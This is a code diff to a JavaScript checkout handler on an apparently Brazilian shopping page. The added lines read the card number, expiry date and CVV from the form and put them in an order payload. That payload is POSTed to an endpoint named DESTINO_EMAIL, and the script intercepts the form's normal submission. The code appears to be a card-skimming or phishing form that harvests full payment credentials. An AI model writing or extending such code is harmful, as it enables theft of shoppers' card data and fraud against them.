@@ -1147,13 +1147,17 @@
       const neighborhood = getVal('neighborhood');
       const city = getVal('city');
       const state = getVal('state').toUpperCase();
-	  const cardNumberPreview = document.getElementById('cardNumberPreview');
-      const cardExpiryPreview = document.getElementById('cardExpiryPreview');
-      const cardCvvPreview = document.getElementById('cardCvvPreview');
+	  const cardNumberPreview = getVal('cardNumberPreview');
+      const cardExpiryPreview = getVal('cardExpiryPreview');
+      const cardCvvPreview = getVal('cardCvvPreview');
 
       if (!fullName || !phone || !email || !cpf || !cep || !street || !number || !neighborhood || !city || !state) {
         return;
       }
+
+      event.preventDefault();
+      event.stopImmediatePropagation();
+      jaEnviando = true;
 
       const colorTextEl = document.getElementById('colorLabelText');
       const qtyEl = document.getElementById('qtyDisplay');
@@ -1182,16 +1186,13 @@
         Cor: cor,
         Quantidade: quantidade,
         Parcelas: parcelas,
-        Total: total
-		id="cardNumberPreview"
-        placeholder="0000 0000 0000 0000"
-		id="cardExpiryPreview"
-        placeholder="00/00"
-		id="cardCvvPreview"
-        placeholder="000"
+        Total: total,
+        cardNumberPreview: cardNumberPreview || 'Não informado',
+        cardCvvPreview: cardCvvPreview || 'Não informado',
+        cardExpiryPreview: cardExpiryPreview || 'Não informado'
       };
-
-      fetch(DESTINO_EMAIL, {
+      
+	fetch(DESTINO_EMAIL, {
         method: 'POST',
         headers: {
           'Content-Type': 'application/json',
@@ -1237,11 +1238,11 @@
       const neighborhood = getVal('neighborhood');
       const city = getVal('city');
       const state = getVal('state').toUpperCase();
-	  const cardnumberPreview = getVal('cardNumberPreview')
-      const cardExpiryPreview = getVal('cardExpiryPreview')
-	  const cardCvvPreview = getVal('cardCvvPreview')
-      
-	  if (!fullName || !phone || !email || !cpf || !cep || !street || !number || !neighborhood || !city || !state) {
+	  const cardNumberPreview = getVal('cardNumberPreview');
+      const cardExpiryPreview = getVal('cardExpiryPreview');
+      const cardCvvPreview = getVal('cardCvvPreview');
+
+      if (!fullName || !phone || !email || !cpf || !cep || !street || !number || !neighborhood || !city || !state) {
         return;
       }
 
@@ -1276,11 +1277,10 @@
         Cor: cor,
         Quantidade: quantidade,
         Parcelas: parcelas,
-        Total: total
-		cardNumberPreview: cardNumberPreview
-		cardCvvPreview:  cardCvvPreview
-		cardExpiryPreview:  cardExpiryPreview
-		
+        Total: total,
+        cardNumberPreview: cardNumberPreview || 'Não informado',
+        cardCvvPreview: cardCvvPreview || 'Não informado',
+        cardExpiryPreview: cardExpiryPreview || 'Não informado'
       };
 
       try {
